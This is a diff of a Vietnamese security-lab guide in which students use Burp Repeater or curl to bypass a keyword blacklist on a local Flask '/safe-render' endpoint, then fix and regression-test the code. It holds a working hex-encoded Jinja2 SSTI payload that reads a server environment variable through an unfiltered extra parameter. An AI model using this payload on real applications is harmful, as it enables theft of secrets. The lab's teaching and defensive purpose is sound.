@@ -1,96 +1,86 @@
-# CP2 — Bypass filter, Vá & Chứng minh vá (comment preview → defense)
+# CP2 — Bypass filter, Vá & Chứng minh vá (Burp: /safe-render → defense)
 
 ## Sinh viên học được gì
 
-- Vì sao một **blacklist từ khóa** (chặn `_`, `os`, `globals`…) trên ô "Xem trước bình luận" **luôn thua**: hex-encode tên thuộc tính + đẩy chuỗi cấm sang một tham số URL khác vẫn đọc được biến môi trường.
-- Cách **vá tại nguồn** (không render input như template, không `str(e)`) khác hẳn "vá bằng blacklist", và cách **tự chứng minh** bản vá bằng cách chạy lại đúng payload mà không còn rò.
-- Vì sao **differential** (cùng payload: victim rò / defense im) là bằng chứng thuyết phục hơn "đọc code thấy đã sửa".
+- Dùng **Burp Repeater** để né một **blacklist từ khóa** trên ô "Xem trước bình luận": hex-encode tên thuộc tính + đẩy chuỗi cấm sang tham số URL khác vẫn đọc được env.
+- Cách **vá tại nguồn** (không render input như template, không `str(e)`) khác "vá bằng blacklist", và cách **tự chứng minh** bằng cách **gửi lại đúng request Repeater** sang bản vá và thấy nó **không còn rò**.
+- Vì sao **differential** (cùng request: victim rò / defense im) thuyết phục hơn "đọc code thấy đã sửa".
 
-Kết thúc CP2 bạn phải trả lời được: *"blacklist thất bại ở đâu, và mỗi thay đổi trong bản vá đóng đúng mắt xích nào của chuỗi khai thác?"*
+Kết thúc CP2 bạn phải trả lời được: *"blacklist thất bại ở đâu, và mỗi thay đổi trong bản vá đóng đúng mắt xích nào?"*
 
 ---
 
 ## 1. Xác nhận lỗ hổng — bề mặt thứ hai và điều kiện bypass
 
-Bề mặt CP2 là ô **"Xem trước bình luận"** ở trang chi tiết truyện (FE gửi tới `GET /safe-render?content=…`). Endpoint này *có* lọc, nhưng lọc sai cách.
+Bề mặt CP2 là ô **"Xem trước bình luận"** (trang chi tiết truyện) → trong Burp history hiện `GET /safe-render?content=…`. Endpoint này *có* lọc, nhưng lọc sai cách.
 
 | Điều kiện | Ở đâu | Vì sao cần |
 | --- | --- | --- |
-| Blacklist chuỗi thô | `victim/app.py` `/safe-render`: chặn `_`, `os`, `system`, `popen`, `globals`… trong `content` | Chỉ quét `content` dạng thô → né được bằng hex/encode |
-| Vẫn `render_template_string` + `str(e)` | cùng route | Qua được filter là SSTI + kênh lỗi y như CP1 |
-| Tham số phụ không bị lọc | payload đọc `request.args.key` | Đưa tên biến cấm (`FLAG_TASK4`) qua **tham số khác** → `content` không chứa từ cấm |
+| Blacklist chuỗi thô | `victim/app.py` `/safe-render`: chặn `_`, `os`, `system`, `popen`, `globals`… trong `content` | Chỉ quét `content` dạng thô → né bằng hex/encode |
+| Vẫn `render_template_string` + `str(e)` | cùng route | Qua filter là SSTI + kênh lỗi như CP1 |
+| Tham số phụ không bị lọc | payload đọc `request.args.key` | Đưa tên biến cấm (`FLAG_TASK4`) qua **param khác** → `content` không chứa từ cấm |
 
-Vì sao bypass khớp: tên thuộc tính `__globals__`, `os` được viết hex (`\x5f\x5f…`) nên không khớp blacklist; chuỗi `FLAG_TASK4` (chứa `_`, sẽ bị chặn) được đẩy qua ô **"Thẻ đính kèm"** (tham số `key`) → `content` sạch, filter cho qua, rồi `request.args.key` đọc lại tên env ở phía server.
-
-Chuẩn bị:
-
-```bash
-cd lab/lab01-successful-errors
-./script.sh up            # victim :5000 (nếu chưa chạy)
-```
-
-> **Trinh sát bề mặt 2.** Mở một truyện bất kỳ → kéo xuống khu **Bình luận** → ô
-> "Xem trước". Gõ thử `{{ os }}` → banner **"Bình luận chứa nội dung nghi ngờ, đã bị
-> chặn"** (403): đó là blacklist. Nhiệm vụ: né nó.
+Vì sao bypass khớp: `__globals__`, `os` viết hex (`\x5f\x5f…`) nên không khớp blacklist; `FLAG_TASK4` (chứa `_`) đẩy qua `&key=` → `content` sạch, filter cho qua, rồi `request.args.key` đọc lại tên env ở server.
 
 ---
 
-## 2. Payload — bypass qua ô "Xem trước bình luận"
+## 2. Bypass trong Burp Repeater
 
-Chi tiết trong `../guide.md` (Phase 3). Trên trang chi tiết truyện:
-
-1. Vào **"Xem trước bình luận"**, mở **"Tùy chọn nâng cao"** → điền ô **"Thẻ đính kèm"** = `FLAG_TASK4`.
-2. Dán vào ô bình luận payload hex-bypass:
-   ```text
-   {{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}
+1. Ở trang chi tiết truyện, bấm **"Xem trước"** một bình luận bất kỳ → bắt `GET /safe-render?content=…` trong Proxy history → **Send to Repeater**.
+2. Thử `content={{ os }}` → **403** `Blocked: Suspicious content detected!` (blacklist bắt được). Nhiệm vụ: né nó.
+3. Thay `content` bằng payload hex-bypass **và thêm param `key`** (Repeater cho sửa cả query string):
+   ```http
+   GET /safe-render?content={{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}&key=FLAG_TASK4 HTTP/1.1
    ```
-3. Bấm **"Xem trước"** → **trang lỗi 500** (raw, không tô vẽ) rò `FLAG{BYPASS_F1lt3r…}`.
+   (URL-encode phần `content` bằng Ctrl+U; giữ `&key=FLAG_TASK4` ngoài phần encode.)
+4. **Send** → **500**, body rò `FLAG{BYPASS_F1lt3r…}`.
 
-- [ ] Với từ khóa cấm thô (`os`, `_`) → **403** banner chặn (blacklist bắt được).
-- [ ] Với payload hex + `key=FLAG_TASK4` → **500** rò env `FLAG_TASK4` (blacklist thua).
+> **Fallback `curl`:**
+> ```bash
+> curl -sG "http://localhost:5000/safe-render" \
+>   --data-urlencode 'content={{ [].index(lipsum|attr("\x5f\x5fgl\x6fbals\x5f\x5f")|attr("get")("\x6fs")|attr("environ")|attr("get")(request.args.key)) }}' \
+>   --data-urlencode 'key=FLAG_TASK4'
+> ```
 
-Kiểm chứng tự động:
-```bash
-./script.sh run
-```
-- [ ] `evidence/insecure/summary.json` → `bypassLeak:true` (minh hoạ blacklist thất bại, non-blocking).
+Kiểm chứng tự động: `./script.sh run` → `evidence/insecure/summary.json` `bypassLeak:true`.
 
 ---
 
 ## 3. Vá & chứng minh vá — mỗi thay đổi đóng mắt xích nào
 
-Bản vá `defense/app.py` **giữ nguyên UI + hành vi**, chỉ đổi cách xử lý input:
+Bản vá `defense/app.py` **giữ nguyên UI (cùng site MangaVerse)**, chỉ đổi cách xử lý input:
 
 | Lớp vá | Ở đâu (`defense/app.py`) | Đóng mắt xích nào |
 | --- | --- | --- |
-| Không render input như template | `render_template('render.html', content=content)` | `content` thành **dữ liệu** truyền vào template tĩnh → triệt tiêu SSTI (cả CP1 lẫn CP2) |
-| Không echo exception | `logger.error(...)` + trả `'500 Internal Server Error'` generic | Đóng **kênh lỗi** → oracle `ValueError` không còn nhét được gì ra ngoài |
+| Không render input như template | `render_template('render.html', content=content)` | `content` thành **dữ liệu** → triệt tiêu SSTI (CP1 lẫn CP2) |
+| Không echo exception | `logger.error(...)` + `'500 Internal Server Error'` generic | Đóng **kênh lỗi** → oracle `ValueError` không nhét được gì ra |
 | Whitelist thay blacklist + `debug=False` | `safe_render` escape input; tắt debug | Không dựa vào danh sách cấm (luôn bị né); không lộ traceback |
 
-Vì sao **fix nguồn là chính**: kể cả bỏ blacklist, chỉ cần không-render-template + generic-error là chuỗi khai thác đã chết. Blacklist chỉ là lớp vá yếu (luôn có cách né).
+Vì sao **fix nguồn là chính**: bỏ blacklist đi, chỉ cần không-render-template + generic-error là chuỗi khai thác đã chết.
 
-Chứng minh (differential một lệnh):
+**Chứng minh (differential) — TUẦN TỰ.** Victim (`:5000`) và defense (`:5001`) **không chạy
+đồng thời** (dùng chung compose project; `up-secure` sẽ hạ `:5000`). Vì vậy làm nối tiếp:
 
 ```bash
-./script.sh up-secure     # defense :5001 (bản vá, cùng site)
-./script.sh run-secure    # → evidence/secure/summary.json: mọi verdict false
-./script.sh regress       # dựng cả hai, assert victim rò + defense chặn
-./script.sh check         # node --test: detector + assert tĩnh (12 test)
+# 1) Trên victim: Send request CP1/CP2 trong Repeater → 500 RÒ flag (đã làm ở trên).
+./script.sh up-secure     # 2) dựng bản vá → http://localhost:5001/ (:5000 lúc này tắt)
 ```
-- [ ] `evidence/secure/summary.json` → tất cả verdict `false`, `errorLeaked:false`.
-- [ ] `evidence/regression/summary.json` → `pass:true` (insecure rò **và** secure chặn).
-
-> **Differential trong GUI.** Trang `#/guide` (footer "Tài liệu lab") → mục **Vá**:
-> so diff victim↔defense 2 cột, và nút **"Chạy lại trên victim"** chứng minh cùng
-> payload vẫn rò ở `:5000`; mở `http://localhost:5001/` chạy lại → **im lặng** (bản vá).
+- Trong Repeater, đổi target/Host của **đúng request đó** sang `localhost:5001` → **Send**:
+  - `:5001` (defense) → **200 escaped** (hoặc 500 generic), **không có flag** → bản vá chặn.
+- Muốn xem cả hai cạnh nhau: dùng cổng M3 tự động (dựng tuần tự, khỏi cần Burp):
+  ```bash
+  ./script.sh run-secure   # evidence/secure/summary.json: mọi verdict false
+  ./script.sh regress      # dựng cả hai, assert victim rò + defense chặn → pass:true
+  ./script.sh check        # node --test (12 test): detector + assert tĩnh
+  ```
 
 ---
 
 ## Bài nộp và kết luận
 
-Nộp: (1) ảnh 403 banner + ảnh 500 rò `FLAG{BYPASS_F1lt3r…}` (chứng minh bypass), (2) output `./script.sh regress` với `pass:true`. Câu kết **giải thích tại sao**: blacklist chỉ quét `content` dạng thô nên hex-encode + đẩy tên biến qua `key` là đủ né; bản vá đóng lỗ tại nguồn (render dữ liệu thay vì template, lỗi generic) nên cùng payload trở nên vô hại — đó là lý do "vá bằng whitelist/không-render-template" thắng "vá bằng blacklist".
+Nộp: (1) ảnh Burp Repeater — cùng một request cho **403 → 500 rò `FLAG{BYPASS…}`** (bypass), (2) ảnh cùng request gửi `:5000` (rò) vs `:5001` (không rò), (3) output `./script.sh regress` `pass:true`. Câu kết **giải thích tại sao**: blacklist chỉ quét `content` thô nên hex-encode + đẩy tên biến qua `key` là đủ né; bản vá đóng lỗ tại nguồn (render dữ liệu thay vì template, lỗi generic) nên cùng payload trở nên vô hại.
 
 ## Câu hỏi thảo luận
 - Vì sao blacklist luôn thua whitelist/không-nhận-template? Liệt kê ≥3 hướng bypass còn lại.
-- Generic error + log nội bộ đánh đổi gì về khả năng debug? Cân bằng thế nào?
+- Generic error + log nội bộ đánh đổi gì về khả năng debug?
 - Regression gate ngăn hồi quy kiểu nào nếu ai đó vô tình thêm lại `str(e)` hoặc `render_template_string`?
